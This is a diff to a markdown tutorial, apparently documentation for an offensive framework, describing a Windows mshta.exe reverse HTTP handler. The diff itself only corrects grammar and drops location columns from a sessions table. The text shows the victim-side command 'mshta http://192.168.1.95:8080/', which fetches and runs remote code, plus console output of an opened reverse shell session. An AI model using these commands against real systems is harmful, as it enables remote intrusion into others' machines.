@@ -36,7 +36,7 @@ Lucky, as you can see, we use `windows/generic/powershell_reverse_tcp` pre-confi
 
 Now we should just execute the `run` command to start our http server and wait for connections. For our module config, `mshta` command will look like this - `mshta http://192.168.1.95:8080/`
 
-After this command executed, we will get the session.
+After this command is executed, we will get the session.
 
 ```
 (hsf: exploit: Windows mshta.exe Reverse HTTP Handler)> run
@@ -57,9 +57,9 @@ Let's check that this works correctly. I'll spawn an interactive connection with
  
 Opened Sessions:
  
-    ID    Platform    Type     Host            Port    Latitude      Longitude    
-    --    --------    ----     ----            ----    --------      ---------    
-    0     windows     shell    192.168.1.65    8888    [redacted]    [redacted] 
+    ID    Platform    Type     Host            Port
+    --    --------    ----     ----            ----
+    0     windows     shell    192.168.1.65    8888
  
 (hsf: exploit: Windows mshta.exe Reverse HTTP Handler)> sessions -i 0
 [*] Interacting with session 0...
